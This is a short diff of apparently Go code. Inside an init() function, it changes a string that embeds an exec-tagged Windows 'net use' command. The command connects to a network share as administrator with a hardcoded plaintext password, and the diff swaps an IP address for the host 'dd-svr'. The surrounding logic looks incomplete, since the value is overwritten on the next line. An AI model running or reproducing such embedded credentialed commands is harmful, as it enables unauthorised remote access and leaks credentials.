@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`net use \\192.168.1.2 /user:administrator DD!@#asd`^^_^^"
+                center = "^^_^^`exec`net use \\dd-svr /user:administrator DD!@#asd`^^_^^"
 		center = pos
 		
 		
